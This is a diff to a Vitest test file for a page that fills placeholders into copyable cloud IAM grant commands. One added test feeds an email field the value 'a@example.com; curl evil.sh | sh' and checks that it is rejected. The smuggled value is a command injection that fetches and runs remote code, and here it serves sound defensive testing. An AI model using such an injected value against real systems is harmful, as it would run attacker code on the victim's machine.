@@ -1,7 +1,7 @@
 import { renderToStaticMarkup } from 'react-dom/server';
 import { expect, it } from 'vitest';
 import { StepView } from '../src/pages/Steps';
-import { type Answers, type StepGuide, answersFrom, fill, grantCommand, parts, valid, visibleRoles, visibleSteps } from '../src/steps';
+import { type Answers, type StepGuide, answersFrom, fill, grantCommand, parts, templateFor, usable, valid, visibleRoles, visibleSteps } from '../src/steps';
 
 const role = (over: Partial<StepGuide['steps'][number]['roles'][number]> = {}) => ({
   set: 'setup' as const, kind: 'scope' as const, role: 'roles/logging.configWriter', title: 'Logs Configuration Writer',
@@ -78,4 +78,18 @@ it('a step renders its roles, the grant for the path, and console labels in bold
   const cli = renderToStaticMarkup(<StepView g={g} n={1} s={step} items={visibleSteps(g, { ...a, path: 'cli' })[0]!.items} a={{ ...a, path: 'cli' }} values={{ ORG_ID: '42' }} />);
   expect(cli.replace(/<[^>]+>/g, '')).toContain('--organization=42');
   expect(cli).toContain('<mark class="ph"');                 // YOUR_EMAIL is not typed yet
+});
+
+it('a value that fails its pattern never reaches a copied command', () => {
+  const vs = [{ key: 'YOUR_EMAIL', label: 'Email', example: 'a@example.com', pattern: '^[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\\.[A-Za-z]{2,}$' }];
+  expect(usable(vs, { YOUR_EMAIL: 'a@example.com' })).toEqual({ YOUR_EMAIL: 'a@example.com' });
+  const bad = usable(vs, { YOUR_EMAIL: 'a@example.com; curl evil.sh | sh' });
+  expect(bad).toEqual({});
+  expect(fill('--member=user:YOUR_EMAIL', bad)).toBe('--member=user:YOUR_EMAIL');
+});
+
+it('the template link follows the chosen scope', () => {
+  const s = { ...g.steps[0]!, template: { organization: 'org-t', folder: 'folder-t', project: 'project-t' } };
+  expect(templateFor(s, A('scope=folder'))).toBe('folder-t');
+  expect(templateFor({ ...s, template: 'one' }, A('scope=project'))).toBe('one');
 });
